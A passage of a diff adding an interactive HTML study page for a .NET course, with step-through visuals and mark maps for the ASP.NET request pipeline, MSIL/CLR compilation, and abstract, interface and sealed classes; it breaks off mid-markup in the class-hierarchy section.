@@ -1,0 +1,995 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<link rel="icon" href="./icons/icon-192.png" sizes="192x192" />
+<link rel="manifest" href="./manifest.webmanifest" />
+<meta name="theme-color" content="#0a0c10" />
+<title>NCC · visuals · one look, one logic</title>
+<script>
+  (function () {
+    try {
+      var s = localStorage.getItem("csit6.theme");
+      if (!s) s = matchMedia("(prefers-color-scheme: light)").matches ? "light" : "dark";
+      document.documentElement.setAttribute("data-theme", s);
+    } catch (e) { document.documentElement.setAttribute("data-theme", "dark"); }
+  })();
+</script>
+<style>
+  :root{
+    --bg:#0a0c10; --panel:#11141a; --panel2:#161a22; --line:#232936;
+    --txt:#e7eaf0; --mut:#9aa3b6; --dim:#8791a6;
+    --acc:#6ee7b7; --warn:#fbbf24; --bad:#f87171; --info:#7dd3fc;
+    --on-acc:#06231a; --line-hover:#31394a;
+    --acc-weak:#0f1a17; --acc-line:#1f4a3d;
+    --code:#0d1117; --shadow:none;
+  }
+  html[data-theme="light"]{
+    --bg:#f6f7f4; --panel:#ffffff; --panel2:#f1f4ec; --line:#e0e5da;
+    --txt:#141a17; --mut:#4f5a6d; --dim:#667080;
+    --acc:#0e9f6e; --warn:#b45309; --bad:#b91c1c; --info:#0369a1;
+    --on-acc:#ffffff; --line-hover:#c9d2c2;
+    --acc-weak:#eafaf2; --acc-line:#b7e6d2;
+    --code:#f2f4ee; --shadow:0 1px 2px rgba(20,30,22,.05),0 8px 24px -16px rgba(20,30,22,.25);
+  }
+  *{box-sizing:border-box}
+  html,body{margin:0;padding:0}
+  body{
+    background:var(--bg); color:var(--txt);
+    font:15px/1.6 ui-sans-serif,system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;
+    zoom:1.08;
+    -webkit-font-smoothing:antialiased;
+    padding:24px 20px 90px;
+  }
+  .wrap{max-width:1040px;margin:0 auto}
+  a{color:var(--acc);text-decoration:none}
+  a:hover{text-decoration:underline}
+  code{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;background:var(--code);border:1px solid var(--line);border-radius:5px;padding:1px 5px;font-size:.9em}
+
+  header.top{display:flex;align-items:flex-end;justify-content:space-between;gap:18px;
+    padding-bottom:15px;border-bottom:1px solid var(--line);flex-wrap:wrap}
+  .eyebrow{margin:0 0 6px;font-size:12px;letter-spacing:.09em;text-transform:uppercase;color:var(--dim)}
+  h1{margin:0;font-size:28px;line-height:1.15;letter-spacing:-.02em;text-wrap:balance}
+  h1 span{color:var(--acc)}
+  .acts{display:flex;gap:8px;align-items:center;flex-wrap:wrap}
+  button,.ghost{
+    font:600 13px/1 inherit;color:var(--txt);background:var(--panel);
+    border:1px solid var(--line);border-radius:9px;padding:8px 11px;cursor:pointer;
+    display:inline-flex;align-items:center;gap:6px;min-height:34px;text-decoration:none;
+  }
+  button:hover,.ghost:hover{border-color:var(--line-hover);text-decoration:none}
+  button:disabled{opacity:.45;cursor:not-allowed}
+  button:focus-visible,a:focus-visible{outline:2px solid var(--acc);outline-offset:2px}
+  .ico{width:15px;height:15px;fill:none;stroke:currentColor;stroke-width:1.7;stroke-linecap:round;stroke-linejoin:round}
+  html[data-theme="dark"] .i-sun{display:none}
+  html[data-theme="light"] .i-moon{display:none}
+
+  .lede{max-width:74ch;color:var(--mut);font-size:14.5px;line-height:1.6;margin:14px 0 0}
+  .lede b{color:var(--txt)}
+
+  .tabs{display:flex;gap:6px;flex-wrap:wrap;margin:16px 0 14px;padding:0}
+  .tabs button{font-size:12.5px;padding:7px 11px;min-height:32px;border-radius:99px;color:var(--mut);font-weight:600}
+  .tabs button em{font-style:normal;font:600 9.5px ui-monospace,monospace;color:var(--dim);margin-left:3px}
+  .tabs button[aria-pressed="true"]{color:var(--acc);border-color:var(--acc-line);background:var(--acc-weak)}
+  .tabs button[aria-pressed="true"] em{color:var(--acc)}
+
+  .vizhead{display:flex;align-items:center;gap:10px;flex-wrap:wrap;margin:0 0 10px}
+  .vtag{font:600 10.5px/1 ui-monospace,monospace;letter-spacing:.1em;color:var(--dim);
+    background:var(--panel2);border:1px solid var(--line);border-radius:6px;padding:5px 8px}
+  .vizhead h2{margin:0;font-size:20px;letter-spacing:-.01em;line-height:1.25}
+  .logicbox{margin:0 0 14px;padding:12px 15px;border-radius:12px;background:var(--acc-weak);
+    border:1px solid var(--acc-line);border-left:3px solid var(--acc)}
+  .logicbox > b{display:block;font:600 9.5px/1.5 ui-monospace,monospace;letter-spacing:.13em;
+    text-transform:uppercase;color:var(--acc);margin-bottom:4px}
+  .logicbox p{margin:0;font-size:14.5px;line-height:1.6;color:var(--txt)}
+  .logicbox p b{color:var(--txt);font-weight:700;letter-spacing:0;text-transform:none;font-family:inherit;font-size:inherit;display:inline}
+
+  .vcard{background:var(--panel);border:1px solid var(--line);border-radius:14px;padding:16px;margin:0 0 13px;box-shadow:var(--shadow)}
+  .vh3{margin:0 0 10px;font-size:12px;letter-spacing:.1em;text-transform:uppercase;color:var(--dim);font-weight:600}
+  .vctl{display:flex;gap:8px;flex-wrap:wrap;align-items:center;margin:0 0 12px}
+  .vctl .go,.go{background:var(--acc);color:var(--on-acc);border:0;font-weight:700}
+  .go:hover{filter:brightness(1.07)}
+  .vstep{margin-left:auto;font:11.5px ui-monospace,monospace;color:var(--dim);white-space:nowrap}
+  .vnote{margin:9px 0 0;font-size:13.2px;line-height:1.6;color:var(--mut)}
+  .vnote b{color:var(--txt)}
+  pre.code{margin:9px 0 0;padding:11px 13px;border-radius:10px;background:var(--code);border:1px solid var(--line);
+    overflow-x:auto;font:12.2px/1.65 ui-monospace,SFMono-Regular,Menlo,monospace;color:var(--txt);white-space:pre}
+  .log{font:12.5px/1.7 ui-monospace,monospace;color:var(--mut);max-height:190px;overflow:auto;
+    white-space:pre-wrap;background:var(--code);border:1px solid var(--line);border-radius:10px;padding:11px 13px}
+  .scrollx{overflow-x:auto;max-width:100%}
+
+  /* vertical pipeline (shared) */
+  .pipe{display:flex;flex-direction:column;gap:6px}
+  .stage{display:flex;gap:11px;align-items:center;border:1px solid var(--line);border-radius:10px;
+    padding:9px 12px;background:var(--panel2);transition:.25s}
+  .stage .no{font:11px ui-monospace,monospace;color:var(--dim);min-width:16px}
+  .stage .name{font-size:13.2px;font-weight:600;min-width:140px}
+  .stage .desc{font-size:12.2px;color:var(--mut);line-height:1.45}
+  .stage.pass{border-color:var(--acc-line)}
+  .stage.pass .no{color:var(--acc)}
+  .stage.stop{border-color:var(--warn);background:color-mix(in srgb,var(--warn) 12%,var(--panel2))}
+  .stage.skip{opacity:.32}
+  .stage.now{box-shadow:0 0 0 2px color-mix(in srgb,var(--acc) 45%,transparent);border-color:var(--acc)}
+  .vkey{display:flex;flex-direction:column;gap:2px;padding:10px 12px;border-radius:10px;background:var(--panel2);
+    border:1px solid var(--line);margin:11px 0 0}
+  .vkey b{font-size:13.5px;color:var(--txt)}
+  .vkey span{font-size:12.8px;line-height:1.55;color:var(--mut)}
+
+  /* trio */
+  .trio{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:9px}
+  .tbox{border:1px solid var(--line);border-radius:10px;background:var(--panel2);padding:11px 12px}
+  .tbox b{display:block;font:700 14px ui-monospace,monospace;color:var(--acc);margin-bottom:3px}
+  .tbox span{font-size:12.2px;line-height:1.5;color:var(--mut)}
+
+  /* tables */
+  table.vtbl{border-collapse:collapse;width:100%;font-size:12.5px;margin:6px 0 0}
+  .vtbl th,.vtbl td{border:1px solid var(--line);padding:7px 9px;text-align:left;vertical-align:top;line-height:1.5}
+  .vtbl th{background:var(--panel2);font-weight:600;font-size:11.5px;color:var(--mut)}
+  .vtbl td:first-child{color:var(--dim);white-space:nowrap}
+
+  /* oop tree */
+  .tree{display:flex;flex-direction:column;align-items:center;gap:3px;margin:4px 0 12px}
+  .trow{display:flex;gap:22px;justify-content:center;flex-wrap:wrap}
+  .tnode{display:flex;flex-direction:column;gap:1px;align-items:center;text-align:center;
+    border:1px solid var(--line);border-radius:10px;background:var(--panel2);padding:8px 14px;min-width:150px}
+  .tnode b{font:600 13px ui-monospace,monospace;color:var(--txt)}
+  .tnode span{font-size:10.5px;color:var(--dim)}
+  .tnode.iface{border-style:dashed;border-color:var(--info)}
+  .tnode.iface b{color:var(--info)}
+  .tnode.abs{border-color:var(--acc);background:var(--acc-weak)}
+  .tnode.abs b{color:var(--acc)}
+  .tnode.seal{border-color:var(--warn)}
+  .tnode.seal b{color:var(--warn)}
+  .tarrow{font:11px ui-monospace,monospace;color:var(--dim);padding:1px 0}
+  .vmsg{margin:10px 0 0;padding:10px 13px;border-radius:10px;border:1px solid var(--line);background:var(--panel2);
+    font-size:13px;line-height:1.6;color:var(--mut)}
+  .vmsg b{color:var(--txt)}
+  .vmsg.ok{border-color:var(--acc-line);background:var(--acc-weak)}
+  .vmsg.ok b{color:var(--acc)}
+  .vmsg.bad{border-color:color-mix(in srgb,var(--bad) 45%,var(--line));background:color-mix(in srgb,var(--bad) 9%,var(--panel2))}
+  .vmsg.bad b{color:var(--bad)}
+  .vmsg.warn{border-color:color-mix(in srgb,var(--warn) 45%,var(--line));background:color-mix(in srgb,var(--warn) 9%,var(--panel2))}
+  .vmsg.warn b{color:var(--warn)}
+
+  /* async lanes */
+  .lanes{display:grid;grid-template-columns:1fr;gap:8px}
+  .lane{display:flex;align-items:center;gap:12px;border:1px solid var(--line);border-radius:10px;background:var(--panel2);padding:11px 13px}
+  .lanename{font:600 10px/1.4 ui-monospace,monospace;letter-spacing:.12em;text-transform:uppercase;color:var(--dim);min-width:92px}
+  .laneval{font-size:13.5px;font-weight:600;color:var(--txt)}
+
+  /* state grid */
+  .stategrid{display:grid;grid-template-columns:minmax(120px,1.5fr) repeat(4,minmax(0,1fr));gap:5px;min-width:520px}
+  .sgcell{padding:8px 9px;border-radius:8px;font-size:12px;line-height:1.35;border:1px solid var(--line);background:var(--panel2);color:var(--mut)}
+  .sghead{font:600 9.5px/1.3 ui-monospace,monospace;letter-spacing:.08em;text-transform:uppercase;color:var(--dim);background:transparent;border-color:transparent;padding:4px 6px}
+  .sgname{font-size:12.5px;font-weight:600;color:var(--txt);cursor:pointer;display:flex;align-items:center}
+  .sgname:hover{border-color:var(--acc)}
+  .sgname.sel{border-color:var(--acc);background:var(--acc-weak);color:var(--acc)}
+  .sgc-on{border-color:var(--acc-line);background:var(--acc-weak);color:var(--acc)}
+  .sgc-set{border-color:var(--acc-line);color:var(--txt)}
+  .sgc-maybe{border-style:dashed;color:var(--dim)}
+  .sgc-off{opacity:.38}
+
+  /* di */
+  .di td{text-align:center}
+  .di td:first-child{text-align:left}
+  .di small{display:block;font-size:10px;color:var(--dim);margin-top:3px}
+  .inst{display:inline-block;font:700 11.5px ui-monospace,monospace;border-radius:6px;padding:3px 7px;margin:1px 2px;
+    border:1px solid var(--line);background:var(--panel2);color:var(--txt)}
+  .inst.s{border-color:var(--acc);color:var(--acc)}
+  .inst.c{border-color:var(--info);color:var(--info)}
+  .inst.t{border-color:var(--warn);color:var(--warn)}
+
+  /* security */
+  .row2{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:11px;align-items:end}
+  .field{display:flex;flex-direction:column;gap:5px;min-width:0}
+  .field label{font-size:10.5px;letter-spacing:.08em;text-transform:uppercase;color:var(--dim)}
+  .field input[type=text],.field input[type=password]{background:var(--panel2);border:1px solid var(--line);color:var(--txt);
+    border-radius:9px;padding:9px 11px;font:13px ui-monospace,SFMono-Regular,Menlo,monospace;outline:none;min-width:0;width:100%}
+  .field input:focus{border-color:var(--acc)}
+  .seg{display:flex;gap:6px;flex-wrap:wrap}
+  .seg button{font-size:12px;min-height:32px;padding:7px 10px}
+  .seg button[aria-pressed="true"]{border-color:var(--acc-line);background:var(--acc-weak);color:var(--acc)}
+  .checks{display:flex;gap:14px;flex-wrap:wrap;margin:10px 0 0}
+  .checks label{display:flex;gap:6px;align-items:center;font-size:12.5px;color:var(--mut);cursor:pointer}
+  .checks input{accent-color:var(--acc);width:15px;height:15px}
+
+  /* hosting */
+  .hflow{display:flex;gap:6px;flex-wrap:wrap;align-items:center;margin:4px 0 10px}
+  .hnode{flex:1 1 150px;min-width:140px;border:1px solid var(--line);border-radius:10px;background:var(--panel2);padding:10px 12px;font-size:12.5px;line-height:1.45}
+  .hnode b{display:block;font-size:12.8px;color:var(--txt);margin-bottom:2px}
+  .hnode span{color:var(--mut);font-size:11.8px}
+  .hnode.hot{border-color:var(--acc);background:var(--acc-weak)}
+  .harrow{color:var(--dim);font-size:14px}
+  .layers{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:12px}
+  .lstack{display:flex;flex-direction:column;gap:4px}
+  .lstack h4{margin:0 0 3px;font-size:12px;letter-spacing:.06em;text-transform:uppercase;color:var(--dim)}
+  .layer{border:1px solid var(--line);border-radius:8px;background:var(--panel2);padding:7px 10px;font-size:12.2px;line-height:1.4;color:var(--txt)}
+  .layer em{display:block;font-style:normal;font-size:10.8px;color:var(--dim)}
+  .layer.acc{border-color:var(--acc-line);background:var(--acc-weak)}
+  .layer.hw{border-style:dashed;color:var(--mut)}
+
+  /* validate */
+  .flow2{display:grid;grid-template-columns:repeat(5,minmax(0,1fr));gap:6px}
+  .fstep{border:1px solid var(--line);border-radius:9px;background:var(--panel2);padding:8px 9px;transition:.2s}
+  .fstep b{display:block;font-size:11px;color:var(--dim);margin-bottom:2px}
+  .fstep span{font-size:11.2px;line-height:1.4;color:var(--mut);display:block}
+  .fstep.on{border-color:var(--acc);background:var(--acc-weak)}
+  .fstep.on b{color:var(--acc)}
+  .fstep.on span{color:var(--txt)}
+
+  /* marks */
+  .writemark{margin:16px 0 0;padding:14px 16px;border-radius:14px;background:var(--panel);border:1px solid var(--line)}
+  .writemark h3{margin:0 0 8px;font-size:12px;letter-spacing:.1em;text-transform:uppercase;color:var(--acc);font-weight:600}
+  ol.marks{list-style:none;margin:0;padding:0;display:flex;flex-direction:column;gap:6px;counter-reset:mk}
+  ol.marks li{display:flex;gap:10px;align-items:baseline;font-size:13px;line-height:1.55;color:var(--mut)}
+  ol.marks li::before{counter-increment:mk;content:counter(mk);flex:0 0 20px;height:20px;display:grid;place-items:center;
+    border:1px solid var(--acc-line);border-radius:50%;font:600 10px ui-monospace,monospace;color:var(--acc)}
+  ol.marks b{flex:0 0 118px;color:var(--txt);font-weight:600;font-size:12.2px}
+  ol.marks span{flex:1;min-width:0}
+
+  footer{margin-top:28px;padding-top:14px;border-top:1px solid var(--line);
+    display:flex;gap:12px;flex-wrap:wrap;font-size:12.5px;color:var(--dim)}
+
+  @media (max-width:820px){
+    .flow2{grid-template-columns:repeat(2,minmax(0,1fr))}
+    .row2{grid-template-columns:1fr}
+    .trio{grid-template-columns:1fr}
+    .layers{grid-template-columns:1fr}
+  }
+  @media (max-width:640px){
+    body{padding:16px 13px 70px}
+    h1{font-size:22px}
+    .vizhead h2{font-size:17.5px}
+    .stage{flex-wrap:wrap;gap:4px 9px}
+    .stage .name{min-width:0}
+    .stage .desc{flex-basis:100%;padding-left:25px}
+    .vcard{padding:13px}
+    .sgcell{font-size:10.8px;padding:6px}
+    ol.marks li{flex-wrap:wrap;gap:2px 9px}
+    ol.marks b{flex:0 0 auto}
+    ol.marks span{flex-basis:100%;padding-left:30px}
+    .vstep{margin-left:0;flex-basis:100%}
+  }
+  @media print{
+    body{zoom:1;padding:0;background:#fff;color:#000}
+    .tabs,.acts,footer{display:none!important}
+    .vcard,.logicbox,.writemark{break-inside:avoid}
+  }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header class="top">
+    <div>
+      <p class="eyebrow">CSC378 · .NET Centric Computing · one look, one logic</p>
+      <h1>See it once, <span>then write it to the marks</span></h1>
+    </div>
+    <div class="acts">
+      <a class="ghost" href="ncc-cram.html">24 answers</a>
+      <a class="ghost" href="index.html">Center</a>
+      <button id="theme" aria-label="Toggle light and dark mode" title="Toggle light / dark">
+        <svg class="ico i-moon" viewBox="0 0 24 24"><path d="M21 12.8A9 9 0 1 1 11.2 3a7 7 0 0 0 9.8 9.8Z"/></svg>
+        <svg class="ico i-sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.5v2M12 19.5v2M4.2 4.2l1.4 1.4M18.4 18.4l1.4 1.4M2.5 12h2M19.5 12h2M4.2 19.8l1.4-1.4M18.4 5.6l1.4-1.4"/></svg>
+      </button>
+    </div>
+  </header>
+
+  <p class="lede">Ten hot topics, each as <b>one interactive picture + a step-through</b>, a single line that holds the whole logic, and the <b>mark map</b> for writing it: which line earns which mark. Change the input, press Run, and watch where the code actually goes — then close the tab and write the same shape on paper.</p>
+
+  <div class="tabs" id="tabs"></div>
+  <div id="stage"></div>
+
+  <footer>
+    <span><a href="ncc-cram.html">Back to the 24 answered questions</a> · <a href="index.html">Center</a></span>
+    <span>Works offline · light / dark · print-ready</span>
+  </footer>
+</div>
+
+<script>
+(function () {
+"use strict";
+
+var stage = document.getElementById("stage");
+var tabsEl = document.getElementById("tabs");
+var timers = [];
+function clearT() { timers.forEach(function (t) { clearTimeout(t); clearInterval(t); }); timers = []; }
+function later(fn, ms) { timers.push(setTimeout(fn, ms)); }
+function esc(s) {
+  return String(s == null ? "" : s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;");
+}
+
+/* =========================================================
+   the ten hot topics
+   ========================================================= */
+var TOPICS = [
+  { id: "flow", nav: "Request flow", u: "U3·U4",
+    tag: "U3 · U4 · HTTP + MVC", title: "One request, end to end",
+    logic: "HTTP is <b>stateless</b>: every request starts from zero and runs the same pipeline — <b>Kestrel → middleware → routing → controller → action result → response</b>. MVC only decides how the answer is built.",
+    marks: [
+      { m: "Opening · 1", t: "MVC separates model (data + rules), view (Razor HTML) and controller (receives the request, returns an <code>IActionResult</code>)." },
+      { m: "Pipeline · 2", t: "Kestrel accepts and parses → middleware in <code>Program.cs</code> order → routing maps the URL to an action → controller executes → action result builds the response." },
+      { m: "MVC pieces · 1", t: "Model = C# classes and validation; View = <code>.cshtml</code>; Controller = class ending <code>Controller</code>, public methods are actions." },
+      { m: "Example · 1", t: "<code>GET /Products/Detail/5</code> → <code>ProductsController.Detail(5)</code> → returns <code>View(model)</code> (HTML). An API returns <code>Ok(model)</code> → JSON." }
+    ],
+    build: function (body) {
+      var STG = [
+        ["Browser", "builds the HTTP request: method, path, headers, optional body"],
+        ["Kestrel", "accepts the connection, parses the HTTP message, feeds the pipeline"],
+        ["Middleware", "runs in registration order: exception → HTTPS → static files → routing"],
+        ["Routing", "matches the URL to an action — here ProductsController.Detail(5)"],
+        ["Model binding", "fills parameters from route / query / form / body; records errors in ModelState"],
+        ["Controller + DI", "the container creates the controller and injects its dependencies"],
+        ["Action", "runs the C# method and returns an IActionResult"],
+        ["Action result", "View → Razor renders HTML; Ok/Json → JSON; BadRequest → 400"],
+        ["Response", "status line + headers + body go back; the pipeline unwinds"]
+      ];
+      var SC = {
+        api:  { label: "GET /api/products/5 → Ok(p)", stop: null, code: "200 OK · JSON", note: "Same pipeline for every request. [ApiController] returns Ok(product) serialised as JSON instead of a Razor view." },
+        view: { label: "GET /Products/Detail/5 → View()", stop: null, code: "200 OK · HTML", note: "All nine stages run. The action returns View(model); Razor renders the .cshtml and the HTML goes back in the response." },
+        miss: { label: "GET /api/products/999 → NotFound()", stop: null, code: "404 Not Found", note: "The action runs, finds no row and returns NotFound(). That is a normal action result, not an exception." },
+        bad:  { label: "POST /api/products (Name missing) → 400", stop: 4, code: "400 Bad Request", note: "Model binding puts the failure in ModelState. [ApiController] short-circuits with 400 automatically — the action never runs." },
+        auth: { label: "GET /Admin/Users (not signed in) → challenge", stop: 2, code: "401 / 302 → login", note: "Authentication/authorization middleware challenges the request. Nothing downstream runs — the controller is never reached." }
+      };
+      body.innerHTML =
+        '<div class="vctl" id="fscen">' +
+          Object.keys(SC).map(function (k) { return '<button class="ghost" data-s="' + k + '">' + esc(SC[k].label) + '</button>'; }).join("") +
+          '<button class="go" id="frun">Run ▶</button></div>' +
+        '<div class="vcard"><div class="pipe" id="fpipe"></div></div>' +
+        '<div class="vcard"><div class="log" id="flog">Pick a request, then press Run.</div></div>';
+
+      var cur = "api";
+      function draw(st) {
+        body.querySelector("#fpipe").innerHTML = STG.map(function (s, i) {
+          return '<div class="stage ' + (st[i] || "") + '"><span class="no">' + (i + 1) + '</span><span class="name">' + esc(s[0]) + '</span><span class="desc">' + esc(s[1]) + '</span></div>';
+        }).join("");
+      }
+      function reset() { clearT(); draw({}); body.querySelector("#flog").textContent = "Pick a request, then press Run."; }
+      function markSel() {
+        Array.prototype.forEach.call(body.querySelectorAll("[data-s]"), function (b) { b.setAttribute("aria-pressed", String(b.dataset.s === cur)); });
+      }
+      function run() {
+        reset();
+        var s = SC[cur], last = s.stop == null ? STG.length - 1 : s.stop, st = {}, log = body.querySelector("#flog");
+        log.textContent = "";
+        for (var i = 0; i <= last; i++) {
+          (function (i) {
+            later(function () {
+              for (var j = 0; j < i; j++) st[j] = "pass";
+              st[i] = "now"; draw(st);
+              log.textContent += "→ " + STG[i][0] + ": " + STG[i][1] + "\n";
+              log.scrollTop = log.scrollHeight;
+              if (i === last) {
+                later(function () {
+                  if (s.stop != null) {
+                    st[i] = "stop";
+                    for (var j = i + 1; j < STG.length; j++) st[j] = "skip";
+                    draw(st);
+                    log.textContent += "\n■ short-circuit at " + STG[i][0] + "\n" + s.code + "\n\n" + s.note;
+                  } else {
+                    st[i] = "pass"; draw(st);
+                    log.textContent += "\n✔ completed — the response unwinds back up the pipeline\n" + s.code + "\n\n" + s.note;
+                  }
+                  log.scrollTop = log.scrollHeight;
+                }, 400);
+              }
+            }, i * 300);
+          })(i);
+        }
+      }
+      body.querySelector("#fscen").addEventListener("click", function (e) {
+        var b = e.target.closest("[data-s]"); if (!b) return;
+        cur = b.dataset.s; reset(); markSel();
+      });
+      body.querySelector("#frun").addEventListener("click", run);
+      markSel(); draw({});
+    }
+  },
+
+  { id: "run", nav: ".NET build & run", u: "U2",
+    tag: "U2 · .NET platform", title: "Compile once to MSIL, run anywhere via the CLR",
+    logic: "Roslyn turns C# into <b>MSIL + metadata</b> inside an assembly; at run time the <b>CLR</b> loads it, verifies it, <b>JIT-compiles</b> it to the CPU's native code and executes it. The <b>CLI</b> (CTS + CLS + VES) is the standard that makes 'many languages, one runtime' work.",
+    marks: [
+      { m: "Definition · 1", t: ".NET compiles a language once to CPU-independent MSIL, which the runtime JIT-compiles to native code when needed." },
+      { m: "Compilation · 1", t: "Roslyn (C# compiler) → MSIL (CIL) + metadata → assembly (<code>.dll</code>). Same IL for F# or VB." },
+      { m: "CLI · 1", t: "CLI = <b>CTS</b> (one type system) + <b>CLS</b> (common language subset) + <b>VES</b> (execution rules)." },
+      { m: "Execution · 1", t: "CLR loads the assembly, verifies type safety, JITs IL to native code, runs it, and adds GC, exceptions and thread management." },
+      { m: "Example · 1", t: "<code>dotnet build</code> writes <code>bin/Debug/net8.0/App.dll</code>; <code>dotnet run</code> starts the CLR, which JITs and runs it." }
+    ],
+    build: function (body) {
+      var STEPS = [
+        { t: "C# source", d: "Program.cs — readable source. C#, F# and VB all target the same runtime.", code: 'Console.WriteLine("Hi");' },
+        { t: "Roslyn compiler", d: "Parses, type-checks and lowers the source; compile errors stop here.", code: "dotnet build" },
+        { t: "MSIL + metadata", d: "CPU-independent IL plus metadata, packed into a self-describing assembly (.dll).", code: 'ldstr "Hi"\ncall void [System.Console]::WriteLine(string)' },
+        { t: "CLR loads + verifies", d: "The CLR loads the assembly, verifies the IL is type-safe, resolves references.", code: "Assembly.Load → type verifier → handles" },
+        { t: "JIT to native", d: "On first call, the JIT compiles each method's IL to native code for this CPU.", code: "IL → x86-64 / ARM64 machine code" },
+        { t: "Execute + manage", d: "Native code runs; the CLR provides GC, exception handling and threads.", code: "output: Hi" }
+      ];
+      body.innerHTML =
+        '<div class="vcard"><div class="vctl">' +
+          '<button class="ghost" id="rprev">← Prev</button><button class="go" id="rnext">Next →</button><button class="ghost" id="rauto">Auto ▶</button>' +
+          '<span class="vstep" id="rstep"></span></div>' +
+          '<div class="pipe" id="rpipe"></div>' +
+          '<div class="vkey" id="rkey"></div><pre class="code" id="rcode"></pre></div>' +
+        '<div class="vcard"><h3 class="vh3">CLI — the three standards behind "any language"</h3>' +
+          '<div class="trio">' +
+            '<div class="tbox"><b>CTS</b><span>Common Type System — one type system shared by all .NET languages.</span></div>' +
+            '<div class="tbox"><b>CLS</b><span>Common Language Specification — the subset every language exposes.</span></div>' +
+            '<div class="tbox"><b>VES</b><span>Virtual Execution System — rules for loading and executing IL.</span></div>' +
+          '</div><p class="vnote"><b>CLI = CTS + CLS + VES.</b> MSIL is CPU-independent; the CLR (which implements the VES) JITs it for the actual machine.</p></div>' +
+        '<div class="vcard"><h3 class="vh3">.NET Framework vs .NET Core / .NET 5+ vs Mono</h3>' +
+          '<div class="scrollx"><table class="vtbl"><tr><th></th><th>.NET Framework</th><th>.NET Core / .NET 5+</th><th>Mono</th></tr>' +
+          '<tr><td>Scope</td><td>Windows only, legacy to 4.8</td><td>Open source, cross-platform, current line</td><td>Third-party implementation for Linux / mobile / Xamarin</td></tr>' +
+          '<tr><td>Delivery</td><td>Installed with Windows</td><td>Side-by-side, NuGet packages, self-contained or framework-dependent</td><td>Bundled with Mono / Xamarin apps</td></tr>' +
+          '<tr><td>Hosting</td><td>IIS with System.Web</td><td>Kestrel, IIS via ANCM, Nginx, Docker</td><td>Embedded, typically mobile</td></tr></table></div></div>';
+
+      var i = 0, auto = null;
+      var pipe = body.querySelector("#rpipe"), key = body.querySelector("#rkey"), code = body.querySelector("#rcode");
+      function draw() {
+        pipe.innerHTML = STEPS.map(function (s, k) {
+          var cl = k < i ? "pass" : k === i ? "now" : "";
+          return '<div class="stage ' + cl + '"><span class="no">' + (k + 1) + '</span><span class="name">' + esc(s.t) + '</span><span class="desc">' + esc(s.d) + '</span></div>';
+        }).join("");
+        key.innerHTML = '<b>Step ' + (i + 1) + ' — ' + esc(STEPS[i].t) + '</b><span>' + esc(STEPS[i].d) + '</span>';
+        code.textContent = STEPS[i].code;
+        body.querySelector("#rstep").textContent = "Step " + (i + 1) + " of " + STEPS.length;
+      }
+      function go(n) { i = Math.max(0, Math.min(STEPS.length - 1, n)); draw(); }
+      function stopAuto() { if (auto) { clearInterval(auto); auto = null; body.querySelector("#rauto").textContent = "Auto ▶"; } }
+      body.querySelector("#rprev").addEventListener("click", function () { go(i - 1); });
+      body.querySelector("#rnext").addEventListener("click", function () { go(i + 1); });
+      body.querySelector("#rauto").addEventListener("click", function () {
+        if (auto) { stopAuto(); return; }
+        if (i === STEPS.length - 1) i = 0;
+        draw(); body.querySelector("#rauto").textContent = "Pause ❚❚";
+        auto = setInterval(function () {
+          if (i >= STEPS.length - 1) { stopAuto(); return; }
+          i++; draw();
+        }, 1250);
+        timers.push(auto);
+      });
+      draw();
+    }
+  },
+
+  { id: "oop", nav: "abstract / interface / sealed", u: "U1",
+    tag: "U1 · Language Preliminaries", title: "abstract class vs interface vs sealed class",
+    logic: "<b>abstract</b> = a partial base class you cannot instantiate (shared code + abstract members, one base). <b>interface</b> = a pure contract a class can implement many of (no instance state). <b>sealed</b> = a leaf you cannot inherit from (CS0509).",
+    marks: [
+      { m: "Abstract · 2", t: "Cannot be instantiated; holds fields, constructors and shared code; abstract members must be overridden; single inheritance. Use for a common base." },
+      { m: "Interface · 2", t: "Contract only — method/property/event signatures, no instance fields; a class can implement many. Use when unrelated types share behaviour." },
+      { m: "Sealed · 2", t: "Blocks inheritance (also can seal one override); use for a protected leaf or to stop fragile base-class chains." },
+      { m: "Program · 2", t: "<code>abstract class Shape { public abstract double Area(); }</code> → <code>class Circle : Shape { override Area() ... }</code>." },
+      { m: "CS0509 · 2", t: "<code>sealed class Square : Shape</code>; then <code>class BigSquare : Square</code> fails with CS0509 — cannot derive from sealed type." }
+    ],
+    build: function (body) {
+      var CARDS = {
+        abs: { name: "abstract class", rule: "A partial base class: it can hold fields, constructors and shared concrete methods, and declare abstract members that every derived class must override. It cannot be instantiated. A class inherits only one base class.",
+          code: 'abstract class Shape {\n  public abstract double Area();\n  public string Describe() => "Area = " + Area();\n}\nclass Circle : Shape {\n  public double R;\n  public override double Area() => 3.14 * R * R;\n}',
+          use: "Several related types share state or logic, and you want one common base contract." },
+        iface: { name: "interface", rule: "A pure contract: method, property and event signatures, no instance fields. A class can implement many interfaces and must supply every member (or take a default implementation).",
+          code: 'interface IShape {\n  double Area();\n  double Perimeter();\n}\nclass Square : IShape {\n  public double Side;\n  public double Area() => Side * Side;\n  public double Perimeter() => 4 * Side;\n}',
+          use: "Unrelated classes must share a contract, or one class must satisfy several roles." },
+        sealed: { name: "sealed class", rule: "A leaf class: nobody can derive from it. sealed can also mark a single overriding method or property to end the chain. It protects invariants and lets the JIT devirtualise calls.",
+          code: 'sealed class Square : Shape {\n  public double Side;\n  public override double Area() => Side * Side;\n}\n// class BigSquare : Square {}   // error CS0509',
+          use: "A leaf must not be extended (security, fixed behaviour), or you want to stop a fragile inheritance chain." }
+      };
+      var cur = "abs";
+      body.innerHTML =
+        '<div class="vctl" id="oopTabs">' +
+          '<button class="ghost" data-o="abs">abstract class</button>' +
+          '<button class="ghost" data-o="iface">interface</button>' +
+          '<button class="ghost" data-o="sealed">sealed class</button></div>' +
+        '<div class="vcard" id="oopCard"></div>' +
+        '<div class="vcard"><h3 class="vh3">The hierarchy in one picture</h3>' +
+          '<div class="tree">' +
+            '<div class="trow"><div class="tnode iface"><b>IShape</b><span>contract · any number of classes</span></div></div>' +
